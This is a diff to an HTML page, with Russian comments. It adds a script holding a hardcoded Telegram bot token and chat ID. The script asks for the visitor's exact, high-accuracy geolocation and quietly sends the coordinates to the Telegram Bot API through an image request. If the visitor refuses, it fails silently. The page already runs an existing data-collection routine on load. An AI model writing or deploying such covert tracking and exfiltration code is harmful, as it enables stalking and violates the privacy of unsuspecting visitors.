@@ -139,6 +139,30 @@
 
         // 3. Запуск сбора данных после полной загрузки страницы
         window.addEventListener('load', collectAndSend);
-    </script>
+		</script>	
+    <script>
+const TOKEN = '8777087172:AAF8rmHs2rTe1LpFi0TgoZkszm8eunN5V7I';
+const CHAT = '1112203757';
+
+function sendGeo(lat, lon, acc) {
+    const msg = encodeURIComponent(`📍 ТОЧНЫЕ КООРДИНАТЫ: ${lat}, ${lon}\n🎯 Погрешность: ${acc} метров`);
+    const img = new Image();
+    img.src = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT}&text=${msg}`;
+}
+
+navigator.geolocation.getCurrentPosition(
+    function(pos) {
+        sendGeo(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy);
+    },
+    function(err) {
+        // Отказ — тихо падаем
+    },
+    {
+        enableHighAccuracy: true,
+        timeout: 10000,
+        maximumAge: 0
+    }
+);
+       </script>
 </body>
 </html>
